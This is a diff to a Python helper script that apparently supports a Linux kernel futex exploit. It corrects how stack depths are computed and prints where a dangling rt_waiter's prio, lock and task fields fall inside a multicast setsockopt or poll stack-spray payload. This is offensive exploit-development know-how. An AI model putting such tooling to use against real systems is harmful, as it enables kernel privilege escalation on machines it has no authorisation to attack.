@@ -155,20 +155,25 @@ def main():
 
     print(f"futex frames : SyS_futex={f_sysf:#x} do_futex={f_dof:#x} "
           f"fwrp={f_fwrp:#x} waiter@sp+{waiter_in_frame:#x}")
-    print(f"rt_waiter    : E-{waiter_depth:#x}   prio -> E-{waiter_depth+0x50:#x}")
+    # depth D means address E-D.  The waiter starts at E-waiter_depth and its
+    # fields live at +0x00..+0x58, i.e. at *shallower* depths (smaller D).
+    print(f"rt_waiter    : E-{waiter_depth:#x}   prio -> E-{waiter_depth-0x50:#x}")
     print()
     print(f"mcast frames : setsockopt={f_syss:#x} udp={f_udp:#x} "
           f"ip={f_ip:#x} do_ip={f_doip:#x} dest=sp+{mcast_dest:#x}")
     print(f"mcast payload: E-{mcast_lo:#x} (deepest) .. E-{mcast_hi:#x} (shallowest)")
-    # mcast_lo is the shallowest (numerically largest, i.e. closest to E) byte.
-    # depth must satisfy  mcast_hi <= waiter_depth(+0x60) <= mcast_lo
-    reach = mcast_hi <= waiter_depth and waiter_depth + 0x60 <= mcast_lo
+    # The payload covers depths [mcast_hi, mcast_lo]; the waiter covers
+    # [waiter_depth-0x58, waiter_depth].  ("mcast_lo" is the deepest byte, i.e.
+    # the largest depth; E-mcast_lo is the lowest address of the copy.)
+    reach = mcast_hi <= waiter_depth - 0x58 and waiter_depth <= mcast_lo
     print(f"  waiter inside payload? {'YES' if reach else 'NO'}")
     if reach:
         # payload index i sits at E-(mcast_lo-i); solve for the waiter fields
-        print(f"  -> prio offset inside payload = {mcast_lo-(waiter_depth+0x50):#x}")
-        print(f"  -> lock offset inside payload = {mcast_lo-(waiter_depth+0x38):#x}")
-        print(f"  -> task offset inside payload = {mcast_lo-(waiter_depth+0x30):#x}")
+        # payload index i is at address E-mcast_lo+i, so
+        # i = (field depth offset) = mcast_lo - waiter_depth + field_off
+        print(f"  -> prio offset inside payload = {mcast_lo-waiter_depth+0x50:#x}")
+        print(f"  -> lock offset inside payload = {mcast_lo-waiter_depth+0x38:#x}")
+        print(f"  -> task offset inside payload = {mcast_lo-waiter_depth+0x30:#x}")
     print()
     print(f"poll frames  : SyS_poll={f_sysp:#x} do_sys_poll={f_dopoll:#x} "
           f"buf@sp+{poll_stack:#x}")
